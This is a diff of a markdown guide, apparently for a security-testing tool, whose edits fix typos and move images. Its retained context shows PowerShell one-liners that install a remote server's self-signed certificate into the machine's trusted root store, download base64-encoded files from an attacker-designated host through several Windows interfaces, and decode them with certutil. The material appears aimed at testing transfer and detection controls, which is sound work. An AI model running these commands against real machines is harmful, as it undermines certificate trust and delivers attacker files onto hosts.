@@ -101,7 +101,7 @@ $ATT_PATH="/";
 $RFILE="testfile_200MB";
 ```
 
-**3. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**3. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -125,7 +125,7 @@ $ie=(New-Object -ComObject InternetExplorer.Application); $ie.visible=$False; $i
 $tmp=($RFILE -replace "\..*",""); $f=((Get-ChildItem -Recurse -Force -Path $env:LOCALAPPDATA\Microsoft\Windows\INetCache -ErrorAction SilentlyContinue).FullName | Out-String -Stream | Select-String -Pattern $tmp | foreach{$_ -replace "`r|`n",""}); Stop-Process -Name "iexplore"; sleep 1; mv -Force ($f -replace "$tmp.*","$tmp*") $pwd\$RFILE; (Get-FileHash $RFILE -Algorithm MD5).Hash;
 ```
 
-**7. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**7. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -246,7 +246,7 @@ $ATT_PATH="/";
 $RFILE="testfile_200MB";
 ```
 
-**3. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**3. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -263,7 +263,7 @@ Invoke-RestMethod -UseBasicParsing -Uri "https://${ATT_HOST}:$ATT_PORT$ATT_PATH$
   * DNS resolvable hostname
   * IP address of web server
 
-**5. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**5. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -386,7 +386,7 @@ $ATT_PATH="/";
 $RFILE="testfile_200MB";
 ```
 
-**3. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**3. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -402,7 +402,7 @@ Invoke-WebRequest -UseBasicParsing -Uri "https://${ATT_HOST}:$ATT_PORT$ATT_PATH$
   * DNS resolvable hostname
   * IP address of web server
 
-**5. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**5. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -456,18 +456,6 @@ $RFILE="testfile_200MB";
 
 **NOTE**: specify target file (i.e. not base64-encoded target file)
 
-<p align="center">
-  <kbd>
-    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/dl/PS/barabbas_-_client_-_win_-_dl_-_PS_-_Msxml2_ServerXMLHTTP_-_1-2.jpg">
-  </kbd>
-</p>
-
-<p align="center">
-  <kbd>
-    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/dl/PS/barabbas_-_client_-_win_-_dl_-_PS_-_Msxml2_ServerXMLHTTP_-_2-2.jpg">
-  </kbd>
-</p>
-
 **4. [CLIENT] download file**
 
 ```
@@ -484,6 +472,18 @@ $tmp="${RFILE}.b64"; $dl=(New-Object -ComObject Msxml2.ServerXMLHTTP); $dl.open(
 ```
 $noBOM=(New-Object -TypeName System.Text.UTF8Encoding $False); [System.IO.File]::WriteAllLines($tmp,$dl.responseText,$noBOM); certutil.exe -decode $tmp $RFILE > $nul; Remove-Item -Force $pwd\$tmp; (Get-FileHash $RFILE -Algorithm MD5).Hash;
 ```
+
+<p align="center">
+  <kbd>
+    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/dl/PS/barabbas_-_client_-_win_-_dl_-_PS_-_Msxml2_ServerXMLHTTP_-_1-2.jpg">
+  </kbd>
+</p>
+
+<p align="center">
+  <kbd>
+    <img src="https://github.com/lighthouseitsecurity/barabbas/wiki/images/client/win/dl/PS/barabbas_-_client_-_win_-_dl_-_PS_-_Msxml2_ServerXMLHTTP_-_2-2.jpg">
+  </kbd>
+</p>
 
 ### (HTTPS with self-signed X.509 certificate) - check certificate
 
@@ -513,7 +513,7 @@ $RFILE="testfile_200MB";
 
 **NOTE**: specify target file (i.e. not base64-encoded target file)
 
-**4. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**4. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -537,7 +537,7 @@ $tmp="${RFILE}.b64"; $dl=(New-Object -ComObject Msxml2.ServerXMLHTTP); $dl.open(
 $noBOM=(New-Object -TypeName System.Text.UTF8Encoding $False); [System.IO.File]::WriteAllLines($tmp,$dl.responseText,$noBOM); certutil.exe -decode $tmp $RFILE > $nul; Remove-Item -Force $pwd\$tmp; (Get-FileHash $RFILE -Algorithm MD5).Hash;
 ```
 
-**8. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**8. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -648,7 +648,7 @@ $RFILE="testfile_200MB";
 
 **NOTE**: specify target file (i.e. not base64-encoded target file)
 
-**4. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**4. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -672,7 +672,7 @@ $tmp="${RFILE}.b64"; $dl=(New-Object -ComObject Msxml2.XMLHTTP); $dl.open("GET",
 $noBOM=(New-Object -TypeName System.Text.UTF8Encoding $False); [System.IO.File]::WriteAllLines($tmp,$dl.responseText,$noBOM); certutil.exe -decode $tmp $RFILE > $nul; Remove-Item -Force $pwd\$tmp; (Get-FileHash $RFILE -Algorithm MD5).Hash;
 ```
 
-**8. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**8. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -756,7 +756,7 @@ $ATT_PATH="/";
 $RFILE="testfile_200MB";
 ```
 
-**3. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**3. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -778,7 +778,7 @@ Start-BitsTransfer -Source "https://${ATT_HOST}:$ATT_PORT$ATT_PATH$RFILE" -Desti
   * DNS resolvable hostname
   * IP address of web server
 
-**6. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**6. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -887,7 +887,7 @@ $ATT_PATH="/";
 $RFILE="testfile_200MB";
 ```
 
-**3. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**3. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -903,7 +903,7 @@ $RFILE="testfile_200MB";
   * DNS resolvable hostname
   * IP address of web server
 
-**5. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**5. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -1052,7 +1052,7 @@ $RFILE="testfile_200MB";
 
 **NOTE**: specify target file (i.e. not base64-encoded target file)
 
-**4. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**4. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -1066,9 +1066,9 @@ $tmp="${RFILE}.b64"; $res=(New-Object -TypeName System.Net.WebClient).DownloadSt
 
 **NOTES**:
   * target web server must host base64-encoded version of target file (with `.b64` appended to filename)
-  * hostname in certificate must be either
-    * DNS resolvable
-    * IP address
+  * the X.509 certificate's `Common Name` field must contain, either:
+    * DNS resolvable hostname
+    * IP address of web server
 
 **6. [CLIENT] wait for file to finish downloading**
 
@@ -1078,7 +1078,7 @@ $tmp="${RFILE}.b64"; $res=(New-Object -TypeName System.Net.WebClient).DownloadSt
 $noBOM=(New-Object -TypeName System.Text.UTF8Encoding $False); [System.IO.File]::WriteAllLines($tmp,$res,$noBOM); certutil.exe -decode $tmp $RFILE > $nul; Remove-Item -Force $pwd\$tmp; (Get-FileHash $RFILE -Algorithm MD5).Hash;
 ```
 
-**8. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**8. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -1228,7 +1228,7 @@ $RFILE="testfile_200MB";
 
 **NOTE**: specify target file (i.e. not base64-encoded target file)
 
-**4. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**4. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -1255,7 +1255,7 @@ $tmp="${RFILE}.b64"; $res=([System.IO.StreamReader]::new([System.Net.WebRequest]
 $noBOM=(New-Object -TypeName System.Text.UTF8Encoding $False); [System.IO.File]::WriteAllLines($tmp,$res,$noBOM); certutil.exe -decode $tmp $RFILE > $nul;Remove-Item -Force $pwd\$tmp; (Get-FileHash $RFILE -Algorithm MD5).Hash;
 ```
 
-**8. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**8. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -1404,7 +1404,7 @@ $ATT_PATH="/";
 $RFILE="testfile_200MB";
 ```
 
-**4. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**4. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -1430,7 +1430,7 @@ $tmp="${RFILE}.b64"; $res=(New-Object -TypeName System.Xml.XmlDocument); $res.Lo
 $noBOM=(New-Object -TypeName System.Text.UTF8Encoding $False); [System.IO.File]::WriteAllLines($tmp,$res.b64,$noBOM); certutil.exe -decode $tmp $RFILE > $nul; Remove-Item -Force $pwd\$tmp; (Get-FileHash $RFILE -Algorithm MD5).Hash;
 ```
 
-**8. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**8. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force;
@@ -1539,7 +1539,7 @@ $RFILE="testfile_200MB";
 
 **NOTE**: specify target file (i.e. not base64-encoded target file)
 
-**4. [CLIENT] download self-signed X.509 certificate and add it to local certficate store**
+**4. [CLIENT] download self-signed X.509 certificate and add it to local certificate store**
 
 ```
 [System.Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12; $webRequest=[Net.WebRequest]::Create("https://$ATT_HOST`:$ATT_PORT/"); try {$webRequest.GetResponse()} catch {}; $cert=$webRequest.ServicePoint.Certificate; $ATT_HOSTNAME=($cert.Issuer.Split(',')[0]).Substring(3); $certBytes=$cert.Export([Security.Cryptography.X509Certificates.X509ContentType]::Cert); $oPem=(New-Object System.Text.StringBuilder); $oPem.AppendLine("-----BEGIN CERTIFICATE-----") > $null; $oPem.AppendLine([System.Convert]::ToBase64String($certBytes,1)) > $null; $oPem.AppendLine("-----END CERTIFICATE-----") > $null; $oPem.ToString() | Out-File $pwd\cert.pem; Import-Certificate -FilePath "$pwd\cert.pem" -CertStoreLocation "Cert:\LocalMachine\Root" > $null; Remove-Item -Force $pwd\cert.pem;
@@ -1563,7 +1563,7 @@ $tmp="${RFILE}.b64"; $dl=(New-Object -ComObject WinHttp.WinHttpRequest.5.1); $dl
 $noBOM=(New-Object -TypeName System.Text.UTF8Encoding $False); [System.IO.File]::WriteAllLines($tmp,$dl.responseText,$noBOM); certutil.exe -decode $tmp $RFILE > $nul; Remove-Item -Force $pwd\$tmp; (Get-FileHash $RFILE -Algorithm MD5).Hash;
 ```
 
-**8. [CLIENT] remove self-signed X.509 certificate from local certficate store**
+**8. [CLIENT] remove self-signed X.509 certificate from local certificate store**
 
 ```
 Get-ChildItem -Path "Cert:\LocalMachine\Root" | Where-Object {$_.Subject -match $ATT_HOSTNAME} | Remove-Item -Force
